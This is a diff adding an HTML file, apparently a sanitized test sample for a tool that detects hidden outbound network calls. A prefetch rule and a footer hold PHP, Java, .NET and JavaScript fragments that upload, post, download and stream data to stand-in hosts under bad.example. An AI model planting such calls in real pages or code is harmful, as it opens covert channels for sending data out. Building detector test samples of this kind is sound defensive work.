@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#139)</title>
+<script type="speculationrules">
+{"prefetch":[{"urls":["https://m139-speculate.bad.example/s"]}]}
+</script>
+</head>
+<body>
+<footer>
+  <?php
+  Http::sink(fopen('php://temp','w'))->get("https://m139-sink-get.bad.example/g");
+  Http::sink('/tmp/x')->post("https://m139-sink-post.bad.example/o");
+  ?>
+  // Java leftover
+  Unirest.options("https://m139-uoptions.bad.example/o");
+  // .NET leftovers
+  await client.DownloadDataTaskAsync("https://m139-downloaddata.bad.example/d");
+  await client.OpenWriteTaskAsync("https://m139-openwrite.bad.example/w");
+  await client.OpenReadTaskAsync("https://m139-openread.bad.example/r");
+  await client.UploadDataTaskAsync("https://m139-uploaddata.bad.example/u", bytes);
+  <script>
+  navigator.share({url: "https://m139-share.bad.example/h"});
+  fetchLater("https://m139-fetchlater.bad.example/f");
+  </script>
+</footer>
+</body>
+</html>
